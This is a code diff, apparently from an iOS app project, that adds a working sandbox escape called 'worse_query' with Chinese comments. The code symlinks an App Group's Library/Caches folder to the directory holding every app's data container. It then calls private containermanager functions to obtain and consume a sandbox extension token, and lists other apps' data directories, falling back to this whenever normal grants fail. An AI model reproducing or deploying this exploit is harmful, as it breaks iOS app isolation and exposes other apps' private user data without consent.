@@ -949,6 +949,134 @@ int sbx_container_tokens(void)
     return ok;
 }
 
+
+
+// ===========================================================================
+//  worse_query: 公开的 iOS 26/27 沙盒逃逸 (github.com/forcequitOS/worse_query)
+//
+//  机制：在自己的 App Group 容器里把 <group>/Library/Caches 换成指向目标目录的
+//  软链接，再向 containermanager 查询 class=7(App Group) / part=3(Library/Caches)，
+//  容器管理器跟随软链接、把解析后的目标当成要授权的路径（不检查是否仍在组内），
+//  于是签发任意目录的沙盒扩展。
+//
+//  我们之前失败的三点：软链接不在 Library/Caches、用 issue_file 而不是查询、
+//  query 没设 part。这里分四层依次尝试，每层都先打点再调用，崩了也能定位。
+// ===========================================================================
+typedef void *(*wq_create_t)(void);
+typedef void  (*wq_u64_t)(void *, uint64_t);
+typedef void  (*wq_cf_t)(void *, CFTypeRef);
+typedef void  (*wq_cfn_t)(void *, CFTypeRef, uint64_t);
+typedef void *(*wq_single_t)(void *);
+typedef char *(*wq_tok_t)(void *);
+typedef void  (*wq_free_t)(void *);
+
+static int wq_layer(void *h, int level, NSString *groupID, NSString *caches)
+{
+    wq_create_t c_create = (wq_create_t)dlsym(h, "container_query_create");
+    wq_u64_t    c_class  = (wq_u64_t)dlsym(h, "container_query_set_class");
+    wq_u64_t    c_part   = (wq_u64_t)dlsym(h, "container_query_set_part");
+    wq_cf_t     c_grpcf  = (wq_cf_t)dlsym(h, "container_query_set_group_identifiers");
+    wq_cfn_t    c_grpcfn = (wq_cfn_t)dlsym(h, "container_query_set_group_identifiers");
+    wq_single_t c_single = (wq_single_t)dlsym(h, "container_query_get_single_result");
+    wq_tok_t    c_token  = (wq_tok_t)dlsym(h, "container_copy_sandbox_token");
+    wq_free_t   c_free   = (wq_free_t)dlsym(h, "container_query_free");
+
+    sbx_log(@"wq L%d: sym=%p class=%p part=%p grp=%p single=%p tok=%p",
+            level, (void *)c_create, (void *)c_class, (void *)c_part,
+            (void *)c_grpcf, (void *)c_single, (void *)c_token);
+    if (!c_create || !c_class || !c_part || !c_single || !c_token) return -100 - level;
+
+    void *q = c_create();
+    if (!q) return -110 - level;
+
+    sbx_log(@"wq L%d: set_class(7)", level);
+    c_class(q, 7);
+    sbx_log(@"wq L%d: set_part(3)", level);
+    c_part(q, 3);
+
+    if (level == 2 && c_grpcf) {
+        sbx_log(@"wq L2: set_group_identifiers(CFString)", level);
+        c_grpcf(q, (__bridge CFTypeRef)groupID);
+    } else if (level == 3 && c_grpcfn) {
+        NSArray *arr = @[groupID];
+        sbx_log(@"wq L3: set_group_identifiers(CFArray,1)", level);
+        c_grpcfn(q, (__bridge CFTypeRef)arr, 1);
+    }
+
+    sbx_log(@"wq L%d: get_single_result", level);
+    void *obj = c_single(q);
+    sbx_log(@"wq L%d: obj=%p", level, obj);
+
+    int granted = 0;
+    if (obj) {
+        sbx_log(@"wq L%d: copy_sandbox_token", level);
+        char *tok = c_token(obj);
+        sbx_log(@"wq L%d: token=%p", level, tok);
+        if (tok) {
+            sbx_consume_fn consume = sbx_consume();
+            int64_t hd = consume ? consume(tok) : -1;
+            sbx_log(@"wq L%d: consume=%lld", level, (long long)hd);
+            if (hd >= 0) granted = 1;
+            free(tok);
+        }
+    }
+    if (c_free) c_free(q);
+
+    if (granted) {
+        // 令牌到手，验证是否真的能列目录
+        NSArray *dirs = [[NSFileManager defaultManager]
+                         contentsOfDirectoryAtPath:@"/var/mobile/Containers/Data/Application"
+                         error:NULL];
+        sbx_log(@"wq L%d: GRANTED, listing=%lu", level, (unsigned long)dirs.count);
+        return (int)dirs.count + 1;
+    }
+    (void)caches;
+    return -120 - level;
+}
+
+static int sbx_worse_query(void)
+{
+    void *h = dlopen("/usr/lib/system/libsystem_containermanager.dylib", RTLD_NOW);
+    if (!h) h = dlopen("/usr/lib/system/libsystem_containermanager.dylib", RTLD_LAZY);
+    if (!h) { sbx_log(@"wq: containermanager dlopen failed"); return -1; }
+
+    NSFileManager *fm = [NSFileManager defaultManager];
+    NSString *target = @"/var/mobile/Containers/Data/Application";
+    NSArray *groups = @[@"group.3ea9199fd34d0f2d.1", @"group.3ea9199fd34d0f2d.2",
+                        @"group.3ea9199fd34d0f2d.3", @"group.3ea9199fd34d0f2d.4",
+                        @"group.3ea9199fd34d0f2d.5"];
+
+    for (NSString *g in groups) {
+        NSURL *u = [fm containerURLForSecurityApplicationGroupIdentifier:g];
+        if (!u) continue;
+        NSString *lib = [u.path stringByAppendingPathComponent:@"Library"];
+        [fm createDirectoryAtPath:lib withIntermediateDirectories:YES attributes:nil error:NULL];
+        NSString *caches = [lib stringByAppendingPathComponent:@"Caches"];
+        [fm removeItemAtPath:caches error:NULL];
+        if (symlink(target.UTF8String, caches.UTF8String) != 0) {
+            sbx_log(@"wq: symlink fail %@ errno=%d", caches, errno);
+            continue;
+        }
+        sbx_log(@"wq: %@/Library/Caches -> %@", g, target);
+
+        // L0: 直接对 Library/Caches 这条软链接签发（不经查询）
+        if (sbx_grant_path(caches)) {
+            NSArray *dirs = [fm contentsOfDirectoryAtPath:target error:NULL];
+            if (dirs.count > 0) {
+                sbx_log(@"wq L0: GRANTED, listing=%lu", (unsigned long)dirs.count);
+                return (int)dirs.count + 1;
+            }
+        }
+        // L1..L3: 查询 class7/part3
+        for (int lv = 1; lv <= 3; lv++) {
+            int r = wq_layer(h, lv, g, caches);
+            sbx_log(@"wq L%d result=%d", lv, r);
+            if (r > 0) return r;
+        }
+    }
+    return 0;
+}
+
 int sandbox_bridge_run(void)
 {
     NSFileManager *fm = [NSFileManager defaultManager];
@@ -1040,6 +1168,17 @@ int sandbox_bridge_run(void)
     // 那个 API 对别人的容器取令牌需要私有 entitlement，普通签名下调用即崩。
     // 先关掉，保住 App 可用；等拿到带 com.apple.private.security.storage.* 的签名再开。
     // g_sbxDiag[2] 保留 1 表示「签发被拒」，语义不变。
+
+    if (grants == 0) {
+        int wq = sbx_worse_query();
+        sbx_log(@"bridge: worse_query returned %d", wq);
+        if (wq > 0) {
+            grants += wq;
+            g_sbxDiag[2] = 0;
+            g_sbxDiag[4] = 1;
+            usedBase = @"worse_query";
+        }
+    }
 
     int apps = 0;
     g_sbxDiag[5] = (int)(docs ? 1 : 0);
